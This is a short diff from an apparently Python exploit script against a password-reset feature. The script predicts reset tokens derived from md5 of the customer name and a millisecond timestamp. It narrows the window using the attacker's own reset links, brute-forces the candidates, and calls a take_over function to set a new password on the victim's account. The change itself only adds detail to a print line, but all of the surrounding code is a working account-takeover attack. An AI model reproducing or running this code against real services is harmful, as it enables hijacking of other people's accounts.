@@ -9,7 +9,7 @@ ms = lambda second, token: next((m for m in range(second * 1000 - 1000, second *
 newer, older = anna.new_tokens(mode, 2)          # her two links give their own milliseconds away
 a, b = ms(before, older), ms(after, newer)
 candidates = range(a + 1, b) if None not in (a, b) and b - a <= 300 else range(0)
-print("%d candidates" % len(candidates))
+print("%d candidates" % len(candidates) + (" (milliseconds %d to %d)" % (a + 1, b - 1) if candidates else ""))
 for token in (md5("%s:%d" % (customer, m)) for m in candidates):
     if opens(mode, token): print("token %s…  → reset page" % token[:8]); sys.exit(new and print("new password %s: %s" % (new, take_over(mode, token, new))))
 if candidates: print("no match")
